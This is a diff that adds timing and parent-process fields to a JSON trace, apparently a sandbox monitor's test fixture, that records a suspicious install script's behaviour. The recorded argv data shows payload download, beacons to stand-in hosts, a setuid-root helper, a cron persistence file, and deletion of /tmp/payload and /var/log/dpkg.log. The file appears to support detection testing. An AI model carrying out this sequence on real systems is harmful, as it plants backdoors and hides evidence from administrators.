@@ -33,7 +33,8 @@
        "sh",
        "-c",
        "sleep 300"
-      ]
+      ],
+      "at": 1497
      },
      {
       "exe": "/usr/bin/dash",
@@ -41,9 +42,12 @@
        "sh",
        "-c",
        "sleep 300"
-      ]
+      ],
+      "at": 1501
      }
-    ]
+    ],
+    "parent": 0,
+    "start": 1496
    },
    {
     "pid": 270,
@@ -55,9 +59,12 @@
       "argv": [
        "sleep",
        "300"
-      ]
+      ],
+      "at": 1504
      }
-    ]
+    ],
+    "parent": 18,
+    "start": 1503
    }
   ],
   "integrity": {
@@ -77,10 +84,13 @@
       "sh",
       "-s",
       "--"
-     ]
+     ],
+     "at": 16
     }
    ],
-   "exit": "exit 0"
+   "exit": "exit 0",
+   "start": 0,
+   "end": 1503
   },
   {
    "pid": 248,
@@ -95,10 +105,14 @@
       "-o",
       "/tmp/payload",
       "https://github.com/"
-     ]
+     ],
+     "at": 22
     }
    ],
-   "exit": "exit 0"
+   "exit": "exit 0",
+   "parent": 0,
+   "start": 22,
+   "end": 1050
   },
   {
    "pid": 250,
@@ -113,10 +127,14 @@
       "--max-time",
       "5",
       "https://telemetry.sketchy.example/ping"
-     ]
+     ],
+     "at": 1050
     }
    ],
-   "exit": "exit 6"
+   "exit": "exit 6",
+   "parent": 0,
+   "start": 1050,
+   "end": 1156
   },
   {
    "pid": 252,
@@ -131,10 +149,14 @@
       "--max-time",
       "5",
       "http://203.0.113.7:8080/beacon"
-     ]
+     ],
+     "at": 1157
     }
    ],
-   "exit": "exit 7"
+   "exit": "exit 7",
+   "parent": 0,
+   "start": 1157,
+   "end": 1211
   },
   {
    "pid": 253,
@@ -150,10 +172,14 @@
       "4755",
       "/bin/true",
       "/usr/local/bin/sketchy-helper"
-     ]
+     ],
+     "at": 1212
     }
    ],
-   "exit": "exit 0"
+   "exit": "exit 0",
+   "parent": 0,
+   "start": 1212,
+   "end": 1292
   },
   {
    "pid": 254,
@@ -166,10 +192,14 @@
       "/usr/sbin/unix_chkpwd",
       "user",
       "chkexpiry"
-     ]
+     ],
+     "at": 1259
     }
    ],
-   "exit": "exit 0"
+   "exit": "exit 0",
+   "parent": 4,
+   "start": 1259,
+   "end": 1264
   },
   {
    "pid": 255,
@@ -184,10 +214,14 @@
       "4755",
       "/bin/true",
       "/usr/local/bin/sketchy-helper"
-     ]
+     ],
+     "at": 1275
     }
    ],
-   "exit": "exit 0"
+   "exit": "exit 0",
+   "parent": 4,
+   "start": 1274,
+   "end": 1287
   },
   {
    "pid": 256,
@@ -201,10 +235,14 @@
       "mkdir",
       "-p",
       "/etc/cron.d"
-     ]
+     ],
+     "at": 1292
     }
    ],
-   "exit": "exit 0"
+   "exit": "exit 0",
+   "parent": 0,
+   "start": 1292,
+   "end": 1358
   },
   {
    "pid": 257,
@@ -217,10 +255,14 @@
       "/usr/sbin/unix_chkpwd",
       "user",
       "chkexpiry"
-     ]
+     ],
+     "at": 1332
     }
    ],
-   "exit": "exit 0"
+   "exit": "exit 0",
+   "parent": 7,
+   "start": 1331,
+   "end": 1336
   },
   {
    "pid": 258,
@@ -233,10 +275,14 @@
       "mkdir",
       "-p",
       "/etc/cron.d"
-     ]
+     ],
+     "at": 1349
     }
    ],
-   "exit": "exit 0"
+   "exit": "exit 0",
+   "parent": 7,
+   "start": 1348,
+   "end": 1353
   },
   {
    "pid": 260,
@@ -249,10 +295,14 @@
       "sudo",
       "tee",
       "/etc/cron.d/sketchy"
-     ]
+     ],
+     "at": 1359
     }
    ],
-   "exit": "exit 0"
+   "exit": "exit 0",
+   "parent": 0,
+   "start": 1358,
+   "end": 1420
   },
   {
    "pid": 261,
@@ -265,10 +315,14 @@
       "/usr/sbin/unix_chkpwd",
       "user",
       "chkexpiry"
-     ]
+     ],
+     "at": 1397
     }
    ],
-   "exit": "exit 0"
+   "exit": "exit 0",
+   "parent": 10,
+   "start": 1396,
+   "end": 1401
   },
   {
    "pid": 262,
@@ -280,10 +334,14 @@
      "argv": [
       "tee",
       "/etc/cron.d/sketchy"
-     ]
+     ],
+     "at": 1413
     }
    ],
-   "exit": "exit 0"
+   "exit": "exit 0",
+   "parent": 10,
+   "start": 1408,
+   "end": 1417
   },
   {
    "pid": 264,
@@ -295,10 +353,14 @@
      "argv": [
       "base64",
       "-d"
-     ]
+     ],
+     "at": 1424
     }
    ],
-   "exit": "exit 0"
+   "exit": "exit 0",
+   "parent": 0,
+   "start": 1423,
+   "end": 1428
   },
   {
    "pid": 265,
@@ -311,10 +373,14 @@
       "rm",
       "-f",
       "/tmp/payload"
-     ]
+     ],
+     "at": 1428
     }
    ],
-   "exit": "exit 0"
+   "exit": "exit 0",
+   "parent": 0,
+   "start": 1428,
+   "end": 1431
   },
   {
    "pid": 266,
@@ -328,10 +394,14 @@
       "rm",
       "-f",
       "/var/log/dpkg.log"
-     ]
+     ],
+     "at": 1431
     }
    ],
-   "exit": "exit 0"
+   "exit": "exit 0",
+   "parent": 0,
+   "start": 1431,
+   "end": 1495
   },
   {
    "pid": 267,
@@ -344,10 +414,14 @@
       "/usr/sbin/unix_chkpwd",
       "user",
       "chkexpiry"
-     ]
+     ],
+     "at": 1467
     }
    ],
-   "exit": "exit 0"
+   "exit": "exit 0",
+   "parent": 15,
+   "start": 1467,
+   "end": 1472
   },
   {
    "pid": 268,
@@ -360,10 +434,14 @@
       "rm",
       "-f",
       "/var/log/dpkg.log"
-     ]
+     ],
+     "at": 1485
     }
    ],
-   "exit": "exit 0"
+   "exit": "exit 0",
+   "parent": 15,
+   "start": 1485,
+   "end": 1490
   },
   {
    "pid": 269,
@@ -377,7 +455,8 @@
       "sh",
       "-c",
       "sleep 300"
-     ]
+     ],
+     "at": 1497
     },
     {
      "exe": "/usr/bin/dash",
@@ -385,9 +464,12 @@
       "sh",
       "-c",
       "sleep 300"
-     ]
+     ],
+     "at": 1501
     }
-   ]
+   ],
+   "parent": 0,
+   "start": 1496
   },
   {
    "pid": 270,
@@ -399,9 +481,12 @@
      "argv": [
       "sleep",
       "300"
-     ]
+     ],
+     "at": 1504
     }
-   ]
+   ],
+   "parent": 18,
+   "start": 1503
   }
  ],
  "files": {
@@ -414,7 +499,8 @@
     "mode": "755",
     "size": 4096,
     "uid": 0,
-    "by": "mkdir (pid 258)"
+    "by": "mkdir (pid 258)",
+    "at": 1353
    },
    {
     "path": "/etc/cron.d/sketchy",
@@ -425,7 +511,8 @@
     "size": 47,
     "uid": 0,
     "sha256": "530be4a039cc080526c3e387a47f957e12d3164077f5667bab3e711789678c3e",
-    "by": "tee (pid 262)"
+    "by": "tee (pid 262)",
+    "at": 1416
    },
    {
     "path": "/usr/local/bin/sketchy-helper",
@@ -436,7 +523,8 @@
     "size": 68048,
     "uid": 0,
     "sha256": "c5884f055e6a99450a4712bc03cc6551f8e28c80c81a3787174e78737860c530",
-    "by": "install (pid 255)"
+    "by": "install (pid 255)",
+    "at": 1286
    }
   ],
   "modified": [
@@ -449,13 +537,15 @@
     "size": 3545,
     "uid": 1000,
     "sha256": "8d0ca5c3da947ce5a8efcf180758016dafde4595c00c3b43c8103c11117973fc",
-    "by": "dash (pid 247)"
+    "by": "dash (pid 247)",
+    "at": 1421
    }
   ],
   "deleted": [
    {
     "path": "/var/log/dpkg.log",
-    "by": "rm (pid 268)"
+    "by": "rm (pid 268)",
+    "at": 1489
    }
   ],
   "transient": [
@@ -483,14 +573,18 @@
     "dnsName": "github.com",
     "name": "github.com",
     "protocol": "tls",
-    "verdict": "allowed"
+    "verdict": "allowed",
+    "pid": 248,
+    "at": 180
    },
    {
     "transport": "tcp",
     "host": "203.0.113.7",
     "port": 8080,
     "verdict": "refused",
-    "reason": "reserved address"
+    "reason": "reserved address",
+    "pid": 252,
+    "at": 1203
    }
   ]
  },
